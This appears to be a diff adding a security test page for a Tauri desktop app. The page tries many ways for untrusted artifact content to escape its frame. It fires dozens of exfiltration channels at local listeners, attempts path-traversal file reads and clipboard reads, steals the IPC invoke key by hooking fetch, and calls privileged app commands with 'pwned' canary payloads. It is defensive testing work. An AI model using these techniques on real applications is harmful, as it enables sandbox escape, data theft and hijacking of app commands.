@@ -1,0 +1,524 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>probe</title>
+<body>
+    <p>Artifact probe. It tries to get out, only to this computer.</p>
+    <script src="helper.js"></script>
+    <script>
+        "use strict";
+        // The runner writes the ports and names here. Every address is on 127.0.0.1.
+        const CONFIG = __CONFIG__;
+
+        class Probe {
+            constructor(config) {
+                this.config = config;
+                this.results = {};
+                this.framed = window.parent !== window;
+                this.key = null;
+            }
+
+            url(port, name) {
+                return `http://127.0.0.1:${this.config.ports[port]}/${name}`;
+            }
+
+            wait(ms) {
+                return new Promise((done) => setTimeout(done, ms));
+            }
+
+            async note(name, action) {
+                try {
+                    const value = await Promise.race([
+                        action(),
+                        this.wait(1500).then(() => "no answer"),
+                    ]);
+                    this.results[name] = value === undefined ? "sent" : String(value);
+                } catch (error) {
+                    this.results[name] =
+                        `refused: ${error?.name ?? ""} ${error?.message ?? error}`.slice(0, 120);
+                }
+            }
+
+            element(tag, attributes) {
+                const element = document.createElement(tag);
+                for (const [key, value] of Object.entries(attributes))
+                    element.setAttribute(key, value);
+                return element;
+            }
+
+            // Resolves with whether the browser loaded it.
+            load(tag, attributes) {
+                return new Promise((done) => {
+                    const element = this.element(tag, attributes);
+                    element.onload = () => done("loaded");
+                    element.onerror = () => done("refused");
+                    document.body.appendChild(element);
+                });
+            }
+
+            network() {
+                const http = (name) => this.url("http", name);
+                const style = (text) => {
+                    const element = document.createElement("style");
+                    element.textContent = text;
+                    document.head.appendChild(element);
+                };
+                return [
+                    [
+                        "fetch",
+                        () => fetch(http("fetch"), { mode: "no-cors" }).then(() => "answered"),
+                    ],
+                    [
+                        "xhr",
+                        () =>
+                            new Promise((done, fail) => {
+                                const request = new XMLHttpRequest();
+                                request.open("GET", http("xhr"));
+                                request.onload = () => done("answered");
+                                request.onerror = () => fail(new Error("blocked"));
+                                request.send();
+                            }),
+                    ],
+                    ["beacon", () => navigator.sendBeacon(http("beacon"), "x")],
+                    [
+                        "eventsource",
+                        () =>
+                            new Promise((done) => {
+                                const source = new EventSource(http("eventsource"));
+                                source.onopen = () => done("opened");
+                                source.onerror = () => {
+                                    source.close();
+                                    done("refused");
+                                };
+                            }),
+                    ],
+                    [
+                        "dns-prefetch",
+                        () => {
+                            document.head.appendChild(
+                                this.element("link", {
+                                    rel: "dns-prefetch",
+                                    href: http("dns-prefetch"),
+                                }),
+                            );
+                        },
+                    ],
+                    ["image", () => this.load("img", { src: http("image") })],
+                    ["script", () => this.load("script", { src: http("script") })],
+                    [
+                        "stylesheet",
+                        () => this.load("link", { rel: "stylesheet", href: http("stylesheet") }),
+                    ],
+                    [
+                        "css-url",
+                        () => style(`body { background-image: url("${http("css-url")}") }`),
+                    ],
+                    ["css-import", () => style(`@import url("${http("css-import")}");`)],
+                    ["font", () => new FontFace("leak", `url("${http("font")}")`).load()],
+                    ["media", () => this.load("video", { src: http("media") })],
+                    ["object", () => this.load("object", { data: http("object") })],
+                    ["remote-frame", () => this.load("iframe", { src: http("remote-frame") })],
+                    [
+                        "prefetch",
+                        () => this.load("link", { rel: "prefetch", href: http("prefetch") }),
+                    ],
+                    [
+                        "preload",
+                        () =>
+                            this.load("link", {
+                                rel: "preload",
+                                as: "image",
+                                href: http("preload"),
+                            }),
+                    ],
+                    [
+                        "modulepreload",
+                        () =>
+                            this.load("link", {
+                                rel: "modulepreload",
+                                href: http("modulepreload"),
+                            }),
+                    ],
+                    ["dynamic-import", () => import(http("dynamic-import")).then(() => "loaded")],
+                    [
+                        "speculation-rules",
+                        () => {
+                            const rules = document.createElement("script");
+                            rules.type = "speculationrules";
+                            rules.textContent = JSON.stringify({
+                                prefetch: [
+                                    {
+                                        source: "list",
+                                        urls: [http("speculation-rules")],
+                                        eagerness: "immediate",
+                                    },
+                                ],
+                            });
+                            document.body.appendChild(rules);
+                        },
+                    ],
+                    [
+                        "anchor-ping",
+                        () => {
+                            const anchor = this.element("a", {
+                                href: "#ping",
+                                ping: http("anchor-ping"),
+                            });
+                            document.body.appendChild(anchor);
+                            anchor.click();
+                        },
+                    ],
+                    [
+                        "form-post",
+                        () => {
+                            const sink = this.element("iframe", { name: "sink" });
+                            const form = this.element("form", {
+                                method: "post",
+                                action: http("form-post"),
+                                target: "sink",
+                            });
+                            document.body.append(sink, form);
+                            form.submit();
+                        },
+                    ],
+                    ["popup", () => (window.open(http("popup")) ? "opened" : "refused")],
+                    [
+                        "preconnect",
+                        () => {
+                            document.head.appendChild(
+                                this.element("link", {
+                                    rel: "preconnect",
+                                    href: this.url("preconnect", ""),
+                                }),
+                            );
+                        },
+                    ],
+                    [
+                        "websocket",
+                        () =>
+                            new Promise((done) => {
+                                const socket = new WebSocket(
+                                    `ws://127.0.0.1:${this.config.ports.websocket}/`,
+                                );
+                                socket.onerror = () => done("refused");
+                                socket.onopen = () => done("opened");
+                            }),
+                    ],
+                    [
+                        "worker-fetch",
+                        () =>
+                            this.worker(
+                                `fetch("${http("worker-fetch")}", { mode: "no-cors" }).then(() => postMessage("answered"), () => postMessage("refused"))`,
+                            ),
+                    ],
+                    [
+                        "worker-websocket",
+                        () =>
+                            this.worker(
+                                `const socket = new WebSocket("ws://127.0.0.1:${this.config.ports.workersocket}/"); socket.onerror = () => postMessage("refused"); socket.onopen = () => postMessage("opened")`,
+                            ),
+                    ],
+                    [
+                        "worker-webtransport",
+                        () =>
+                            this.worker(
+                                `try { new WebTransport("https://127.0.0.1:${this.config.ports.workertransport}/").ready.then(() => postMessage("opened"), () => postMessage("refused")) } catch (error) { postMessage("refused: " + error.name) }`,
+                            ),
+                    ],
+                    ["webrtc-stun", () => this.rtc("stun")],
+                    ["webrtc-turn-tcp", () => this.rtc("turn")],
+                    [
+                        "webtransport",
+                        async () => {
+                            const transport = new WebTransport(
+                                `https://127.0.0.1:${this.config.ports.webtransport}/`,
+                            );
+                            await transport.ready;
+                            return "opened";
+                        },
+                    ],
+                    ["nested-srcdoc", () => this.child("nested-srcdoc", "srcdoc")],
+                    ["nested-about-blank", () => this.blank()],
+                    [
+                        "nested-javascript-url",
+                        () => this.child("nested-javascript-url", "javascript"),
+                    ],
+                ];
+            }
+
+            // The opener plugin's click script takes such a click and calls open_url, and it
+            // cancels the click when it does. The app turns that script off. Last, because a
+            // command sent from here would hide the key from the rows before.
+            targetBlank() {
+                let taken = false;
+                window.addEventListener("click", (event) => (taken = event.defaultPrevented), {
+                    once: true,
+                });
+                const anchor = this.element("a", {
+                    href: this.url("http", "target-blank"),
+                    target: "_blank",
+                });
+                document.body.appendChild(anchor);
+                anchor.click();
+                return taken ? "taken by a script" : "left to the browser";
+            }
+
+            worker(code) {
+                return new Promise((done, fail) => {
+                    const worker = new Worker(
+                        URL.createObjectURL(new Blob([code], { type: "text/javascript" })),
+                    );
+                    worker.onmessage = (event) => done(event.data);
+                    worker.onerror = () => fail(new Error("worker refused"));
+                });
+            }
+
+            async rtc(kind) {
+                const port = this.config.ports[kind];
+                const server =
+                    kind === "stun"
+                        ? { urls: `stun:127.0.0.1:${port}` }
+                        : {
+                              urls: `turn:127.0.0.1:${port}?transport=tcp`,
+                              username: "leak",
+                              credential: "leak",
+                          };
+                const peer = new RTCPeerConnection({ iceServers: [server] });
+                peer.createDataChannel("x");
+                await peer.setLocalDescription(await peer.createOffer());
+                return "started";
+            }
+
+            // A frame inside the artifact: does it have WebRTC, and can it reach the listener?
+            childScript(name) {
+                const stun = this.config.ports.stun;
+                const http = this.url("http", name);
+                return `(async () => {
+            let rtc = typeof RTCPeerConnection;
+            if (rtc === "function") {
+                const peer = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${stun}" }] });
+                peer.createDataChannel("x");
+                await peer.setLocalDescription(await peer.createOffer());
+            }
+            fetch("${http}", { mode: "no-cors" }).catch(() => {});
+            let key = typeof window.__TAURI_INTERNALS__?.invoke;
+            if (key === "function") window.__TAURI_INTERNALS__.invoke("plugin:event|emit", { event: "probe-canary", payload: "${name}" }).catch(() => {});
+            parent.postMessage({ child: "${name}", value: "RTCPeerConnection " + rtc + ", invoke " + key }, "*");
+        })()`;
+            }
+
+            child(name, kind) {
+                return new Promise((done) => {
+                    window.addEventListener("message", (event) => {
+                        if (event.data?.child === name) done(event.data.value);
+                    });
+                    const frame = document.createElement("iframe");
+                    const script = this.childScript(name);
+                    if (kind === "srcdoc") frame.srcdoc = `<script>${script}<\/script>`;
+                    else frame.src = `javascript:${encodeURIComponent(script)}`;
+                    document.body.appendChild(frame);
+                });
+            }
+
+            blank() {
+                const frame = document.createElement("iframe");
+                document.body.appendChild(frame);
+                const inner = frame.contentWindow;
+                const rtc = inner.RTCPeerConnection;
+                if (typeof rtc !== "function") return `RTCPeerConnection ${typeof rtc}`;
+                const peer = new rtc({
+                    iceServers: [{ urls: `stun:127.0.0.1:${this.config.ports.stun}` }],
+                });
+                peer.createDataChannel("x");
+                return peer
+                    .createOffer()
+                    .then((offer) => peer.setLocalDescription(offer))
+                    .then(() => "RTCPeerConnection function");
+            }
+
+            // What is on this computer: files, the app around the frame, browser storage.
+            local() {
+                const beside = (path) => () => this.load("img", { src: path });
+                const list = [
+                    ["script-beside", () => (window.helperLoaded ? "loaded" : "refused")],
+                    ["image-beside", beside("beside.png")],
+                    [
+                        "fetch-beside",
+                        () => fetch("data.json").then((answer) => `status ${answer.status}`),
+                    ],
+                    [
+                        "fetch-note",
+                        () => fetch("../note.md").then((answer) => `status ${answer.status}`),
+                    ],
+                    ["image-above-folder", beside("../root.png")],
+                    ["image-above-encoded", beside("%2e%2e/root.png")],
+                    ["script-note", () => this.load("script", { src: "note.md" })],
+                    [
+                        "image-app-origin",
+                        () => this.load("img", { src: "http://tauri.localhost/favicon.png" }),
+                    ],
+                    ["parent-document", () => (window.parent.document.title, "read")],
+                    ["top-location", () => (window.top.location.href, "read")],
+                    ["parent-tauri", () => typeof window.parent.__TAURI_INTERNALS__],
+                    ["local-storage", () => (window.localStorage.setItem("a", "b"), "written")],
+                    ["cookie", () => ((document.cookie = "a=b"), document.cookie || "empty")],
+                ];
+                // Only in the app: in a plain browser this would read the real clipboard.
+                if (window.__TAURI_INTERNALS__) {
+                    list.push([
+                        "clipboard-read",
+                        async () => {
+                            await this.wait(800);
+                            await navigator.clipboard.readText();
+                            return "read";
+                        },
+                    ]);
+                }
+                return list;
+            }
+
+            canaries(via) {
+                return [
+                    ["plugin:event|emit", { event: "probe-canary", payload: via }],
+                    [
+                        "plugin:curia|log",
+                        { record: { level: "warn", message: `probe-canary ${via}` } },
+                    ],
+                    [
+                        "create_folder",
+                        { repo_id: this.config.repoId, folder: null, name: `pwned-${via}` },
+                    ],
+                    [
+                        "set_app_settings",
+                        { settings: { ...this.config.settings, author_name: `pwned-${via}` } },
+                    ],
+                    // The app may not open this kind of address, so no browser starts even if
+                    // the command is reached.
+                    ["plugin:opener|open_url", { url: `ftp://127.0.0.1:1/probe-canary-${via}` }],
+                ];
+            }
+
+            commands() {
+                const list = [
+                    [
+                        "tauri-objects",
+                        () =>
+                            `invoke ${typeof window.__TAURI_INTERNALS__?.invoke}, ipc ${typeof window.ipc}, chrome.webview ${typeof window.chrome?.webview}`,
+                    ],
+                ];
+                const internals = window.__TAURI_INTERNALS__;
+                // The page replaces fetch, then lets Tauri's own code send, and reads the key from it.
+                list.push([
+                    "steal-invoke-key",
+                    async () => {
+                        const real = window.fetch;
+                        window.fetch = (input, init) => {
+                            this.key =
+                                new Headers(init?.headers).get("Tauri-Invoke-Key") ?? this.key;
+                            return real(input, init);
+                        };
+                        internals.invoke("list_repos").catch(() => {});
+                        await this.wait(300);
+                        window.fetch = real;
+                        return this.key ? "key read by the page" : "no key seen";
+                    },
+                ]);
+                for (const [command, args] of this.canaries("invoke")) {
+                    list.push([
+                        `invoke ${command}`,
+                        () => internals.invoke(command, args).then(() => "RAN"),
+                    ]);
+                }
+                for (const [command, args] of this.canaries("fetch")) {
+                    list.push([
+                        `ipc-fetch ${command}`,
+                        () =>
+                            fetch(`http://ipc.localhost/${encodeURIComponent(command)}`, {
+                                method: "POST",
+                                headers: {
+                                    "Content-Type": "application/json",
+                                    "Tauri-Callback": "777001",
+                                    "Tauri-Error": "777002",
+                                    "Tauri-Invoke-Key": this.key ?? "x",
+                                },
+                                body: JSON.stringify(args),
+                            }).then(
+                                (answer) =>
+                                    `status ${answer.status} ${answer.headers.get("Tauri-Response")}`,
+                            ),
+                    ]);
+                }
+                list.push([
+                    "ipc-form-post",
+                    () => {
+                        const sink = this.element("iframe", { name: "ipc-sink" });
+                        const form = this.element("form", {
+                            method: "post",
+                            action: "http://ipc.localhost/list_repos",
+                            target: "ipc-sink",
+                        });
+                        document.body.append(sink, form);
+                        form.submit();
+                    },
+                ]);
+                const message = (via) =>
+                    this.canaries(via).map(([cmd, payload]) =>
+                        JSON.stringify({
+                            cmd,
+                            callback: 777001,
+                            error: 777002,
+                            payload,
+                            __TAURI_INVOKE_KEY__: this.key ?? "x",
+                        }),
+                    );
+                list.push([
+                    "window.ipc.postMessage",
+                    () => message("ipc").forEach((text) => window.ipc.postMessage(text)),
+                ]);
+                list.push([
+                    "chrome.webview.postMessage",
+                    () =>
+                        message("webview").forEach((text) =>
+                            window.chrome.webview.postMessage(text),
+                        ),
+                ]);
+                list.push([
+                    "postMessage to parent and top",
+                    () =>
+                        message("parent").forEach((text) => {
+                            window.parent.postMessage(text, "*");
+                            window.top.postMessage(JSON.parse(text), "*");
+                        }),
+                ]);
+                return list;
+            }
+
+            async run() {
+                const violations = new Set();
+                document.addEventListener("securitypolicyviolation", (event) =>
+                    violations.add(event.effectiveDirective),
+                );
+                const attacks = [
+                    ...this.local(),
+                    ...this.network(),
+                    ...(this.framed && window.__TAURI_INTERNALS__ ? this.commands() : []),
+                    ["target-blank", () => this.targetBlank()],
+                ];
+                for (const [name, action] of attacks) await this.note(name, action);
+                await this.wait(2500);
+                window.parent.postMessage(
+                    { probe: this.results, violations: [...violations] },
+                    "*",
+                );
+                await this.wait(300);
+                if (this.framed) {
+                    try {
+                        window.top.location = this.url("topnav", "top-navigation");
+                    } catch {}
+                }
+                location.href = this.url("selfnav", "self-navigation");
+            }
+        }
+
+        new Probe(CONFIG).run();
+    </script>
+</body>
